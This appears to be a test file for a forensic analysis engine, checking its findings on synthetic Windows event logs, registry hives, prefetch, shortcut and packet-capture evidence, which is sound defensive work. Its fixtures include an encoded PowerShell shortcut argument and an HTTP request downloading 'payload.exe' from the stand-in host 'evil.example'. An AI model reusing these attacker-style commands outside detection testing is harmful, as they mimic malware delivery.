@@ -1,0 +1,145 @@
+"""Windows artifact specialists through API -> runner -> engine on SYNTHETIC fixtures (tests/fixtures/winfix.py: built from the public layouts, NOT captured from a real Windows system).
+Every test here is FIXTURE-based (real engine, real runner, real authorization/audit/report; synthetic evidence bytes). No external tool is involved, so nothing here is skipped for tool absence."""
+import datetime as dt
+import hashlib
+import os
+import struct
+import sys
+import unittest
+from pathlib import Path
+
+sys.path[:0] = [str(Path(__file__).resolve().parent), str(Path(__file__).resolve().parents[1]), str(Path(__file__).resolve().parents[1] / "fixtures")]
+import test_engine_forensics as _tf  # noqa: E402
+import test_engine_investigate as _ti  # noqa: E402
+import test_engine_malware as _tm  # noqa: E402
+import winfix as W  # noqa: E402
+from argus_core.engine.report import verify_report  # noqa: E402
+
+IP = "203.0.113.9"
+T0 = dt.datetime(2024, 3, 5, 12, 0, 0, tzinfo=dt.timezone.utc)
+
+
+def _ev(rid, eid, provider, channel, sec, data, level=0):
+    return dict(provider=provider, event_id=eid, level=level, ts=W.ft(2024, 3, 5, 12, sec // 60, sec % 60), record_id=rid, channel=channel, computer="WS-01", data=data)
+
+
+def evtx_bytes():
+    sec = "Microsoft-Windows-Security-Auditing"
+    ev = [_ev(100 + i, 4625, sec, "Security", i, [("TargetUserName", "administrator"), ("IpAddress", IP), ("LogonType", "3")]) for i in range(1, 7)]
+    ev.append(_ev(107, 4624, sec, "Security", 9, [("TargetUserName", "administrator"), ("IpAddress", IP), ("LogonType", "3")]))
+    ev.append(_ev(108, 7045, "Service Control Manager", "System", 300, [("ServiceName", "WinUpdateSvc"), ("ImagePath", "C:\\Users\\Public\\svc.exe"), ("ServiceType", "user mode service")], 4))
+    ev.append(_ev(109, 1102, "Microsoft-Windows-Eventlog", "Security", 360, [("SubjectUserName", "administrator")], 4))
+    return W.build_evtx(ev)
+
+
+def pcap_with(ip):
+    base = int(T0.timestamp())
+    return _tf.make_pcap([(base + 2, _tf._eth_ip(6, ip, "10.0.0.5", struct.pack(">HHIIBBHHH", 50000, 3389, 0, 0, 0x50, 2, 1000, 0, 0))),
+                          (base + 8, _tf._eth_ip(6, ip, "10.0.0.5", struct.pack(">HHIIBBHHH", 50000, 3389, 0, 0, 0x50, 16, 1000, 0, 0)))])
+
+
+class Windows(_ti.Investigate):
+    def _go(self, *blobs):
+        self.start()
+        evs = [self.upload(b, f"item{i}.bin") for i, b in enumerate(blobs)]
+        rid = self.investigate(*evs)
+        self.assertEqual(rid.status_code, 202, rid.text)
+        rid = rid.json()["id"]
+        done = self.runner().run_request(rid)
+        ts = self.tasks_of(rid)
+        self.assertEqual(done["status"], "completed", {n: (t["state"], t.get("error_code")) for n, t in ts.items() if t["state"] not in ("completed", "cancelled")})
+        rep = self.call("GET", f"/v1/engine/requests/{rid}/report", "alice").json()
+        self.assertTrue(verify_report(rep))
+        return ts, rep
+
+    def test_evtx_pcap_lnk_single_request_with_cross_evidence_correlation(self):
+        lnk = W.build_lnk(local_path="C:\\Windows\\System32\\cmd.exe", created=W.ft(2024, 3, 1), accessed=W.ft(2024, 3, 2), written=W.ft(2024, 3, 3), size=1234, args="/c powershell -enc AAAA")
+        ts, rep = self._go(evtx_bytes(), pcap_with(IP), lnk)
+        kinds = {i: ts[f"e{i}.classify"]["result"]["result"]["output"]["evidence_type"] for i in range(3)}
+        self.assertEqual(kinds, {0: "evtx", 1: "pcap", 2: "windows_lnk"})
+        self.assertEqual((ts["e0.windows"]["state"], ts["e1.windows"]["state"], ts["e2.windows"]["state"]), ("completed", "cancelled", "completed"))
+        self.assertEqual((ts["e1.pcap"]["state"], ts["e0.pcap"]["state"], ts["e0.malware"]["state"], ts["e2.authlog"]["state"]), ("completed", "cancelled", "cancelled", "cancelled"))
+        rules = {f["rule"] for f in rep["findings"] if f["rule"]}
+        self.assertEqual(rules, {"win_failed_logon_burst", "win_logon_after_failures", "win_service_installed", "win_log_cleared", "lnk_interpreter_arguments",
+                                 "shared_address_log_capture", "service_installed_after_logon"})
+        burst = next(f for f in rep["findings"] if f["rule"] == "win_failed_logon_burst")
+        self.assertIn(f"6 failed Windows logons (4625) from {IP}", burst["title"])                         # ground truth: six 4625 events
+        svc = next(f for f in rep["findings"] if f["rule"] == "win_service_installed")
+        self.assertEqual(svc["severity"], "medium")
+        self.assertIn("from a user-writable location", svc["title"])
+        self.assertEqual({c["rule"] for c in rep["correlations"]}, {"shared_address_log_capture", "service_installed_after_logon"})
+        self.assertTrue(all(f["basis"] for f in rep["findings"]))
+        kinds_tl = {e["kind"] for e in rep["timeline"]}
+        self.assertTrue({"win.logon_success", "win.service_installed", "win.log_cleared", "lnk.target_written"} <= kinds_tl)
+        times = [e["when_utc"] for e in rep["timeline"]]
+        self.assertEqual(times, sorted(times))
+
+    def test_hive_executable_prefetch_amcache_hash_correlation(self):
+        pe = _tm.build_pe(["ExitProcess", "GetStdHandle"], section_flags=0x60000020) + os.urandom(24)
+        sha1 = hashlib.sha1(pe).hexdigest()
+        tree = {"name": "ROOT", "ts": W.ft(2024, 3, 9), "children": [
+            {"name": "Microsoft", "children": [{"name": "Windows", "children": [{"name": "CurrentVersion", "children": [
+                {"name": "Run", "ts": W.ft(2024, 3, 4), "values": [("Upd", W.reg_sz("C:\\Users\\bob\\AppData\\Roaming\\upd.exe"))]}]}]}]},
+            {"name": "Root", "children": [{"name": "InventoryApplicationFile", "children": [
+                {"name": "evil.exe|1", "ts": W.ft(2024, 3, 3, 10, 45, 59), "values": [("LowerCaseLongPath", W.reg_sz("c:\\users\\bob\\downloads\\evil.exe")), ("Name", W.reg_sz("evil.exe")),
+                                                                                    ("FileId", W.reg_sz("0000" + sha1)), ("Size", W.reg_dword(len(pe)))]}]}]}]}
+        hive = W.build_hive(tree, name="Amcache" + os.urandom(2).hex())
+        pf = W.build_prefetch(23, exe="EVIL.EXE", path_hash="1A2B3C4D", run_count=3, last_runs=[W.ft(2024, 3, 3, 10, 46, 0)], files=["\\VOLUME{01}\\USERS\\BOB\\DOWNLOADS\\EVIL.EXE", "\\VOLUME{01}\\WINDOWS\\SYSTEM32\\NTDLL.DLL"],
+                              volume_device="\\DEVICE\\HARDDISKVOLUME2", volume_serial=0x1234ABCD, volume_created=W.ft(2024, 1, 1))
+        ts, rep = self._go(hive, pe, pf)
+        kinds = {i: ts[f"e{i}.classify"]["result"]["result"]["output"]["evidence_type"] for i in range(3)}
+        self.assertEqual(kinds, {0: "registry_hive", 1: "executable", 2: "windows_prefetch"})
+        self.assertEqual((ts["e0.windows"]["state"], ts["e1.malware"]["state"], ts["e2.windows"]["state"], ts["e1.windows"]["state"]), ("completed", "completed", "completed", "cancelled"))
+        rules = {f["rule"] for f in rep["findings"] if f["rule"]}
+        self.assertEqual(rules, {"autorun_user_writable", "amcache_user_writable", "prefetch_user_writable", "amcache_hash_matches_executable"})
+        cor = next(c for c in rep["correlations"] if c["rule"] == "amcache_hash_matches_executable")
+        self.assertIn(sha1[:12], cor["title"])                                                               # ground truth: the hive records the SHA-1 of the very bytes in evidence 1
+        self.assertEqual(len(cor["evidence_ids"]), 2)
+        self.assertIn("does not prove the file was executed", cor["not_established"])
+        self.assertIn("prefetch.run", {e["kind"] for e in rep["timeline"]})
+
+    def test_negative_control_unrelated_hash_does_not_correlate(self):
+        pe = _tm.build_pe(["ExitProcess"], section_flags=0x60000020) + os.urandom(24)
+        tree = {"name": "ROOT", "children": [{"name": "Root", "children": [{"name": "InventoryApplicationFile", "children": [
+            {"name": "x|1", "values": [("LowerCaseLongPath", W.reg_sz("c:\\users\\bob\\downloads\\x.exe")), ("FileId", W.reg_sz("0000" + "00" * 20))]}]}]}]}
+        ts, rep = self._go(W.build_hive(tree, name="N" + os.urandom(2).hex()), pe)
+        self.assertEqual([c for c in rep["correlations"] if c["rule"] == "amcache_hash_matches_executable"], [])
+
+    def test_mam_compressed_prefetch_is_reported_unsupported_not_guessed(self):
+        self.start()
+        ev = self.upload(b"MAM\x04" + struct.pack("<I", 4000) + os.urandom(200), "w10.pf")
+        r = self.investigate(ev)
+        self.assertEqual(r.status_code, 202)
+        rid = r.json()["id"]
+        self.runner().run_request(rid)
+        t = self.tasks_of(rid)["e0.windows"]
+        self.assertEqual(t["state"], "failed")
+        self.assertEqual(t["error_code"], "unsupported_input")                                      # the tool refused it with a precise code; nothing was guessed
+
+
+def _rich_pcap():
+    def tcp(src, dst, sport, dport, flags, payload=b""):
+        return _tf._eth_ip(6, src, dst, struct.pack(">HHIIBBHHH", sport, dport, 0, 0, 0x50, flags, 1000, 0, 0) + payload)
+    b = int(T0.timestamp())
+    pk = [(b + 1, tcp("10.0.0.9", "10.0.0.1", 40000, 80, 0x18, b"GET /dl/payload.exe?token=SECRET HTTP/1.1\r\nHost: evil.example\r\nUser-Agent: curl/8\r\n\r\n"))]
+    pk += [(b + 3 + i * 0.01, tcp(IP, "10.0.0.1", 50000, 1000 + i, 0x02)) for i in range(25)]
+    return _tf.make_pcap(pk)
+
+
+def _pcap_test(self):
+    """FIXTURE pcap through the real engine: HTTP request (query dropped), SYN scan from the same address the EVTX names -> cross-evidence correlation."""
+    ts, rep = self._go(_rich_pcap(), evtx_bytes())
+    rules = {f["rule"] for f in rep["findings"] if f["rule"]}
+    self.assertTrue({"http_executable_request", "syn_port_scan", "win_failed_logon_burst", "shared_address_log_capture"} <= rules, rules)
+    scan = next(f for f in rep["findings"] if f["rule"] == "syn_port_scan")
+    self.assertIn(f"{IP} sent connection attempts (SYN) to 25 different ports", scan["title"])
+    self.assertNotIn("SECRET", str(rep))
+
+
+Windows.test_pcap_http_scan_and_windows_log_share_an_address = _pcap_test
+
+for _n in [n for n in dir(_ti.Investigate) if n.startswith("test_") and n not in Windows.__dict__]:
+    setattr(Windows, _n, None)
+
+if __name__ == "__main__":
+    unittest.main()
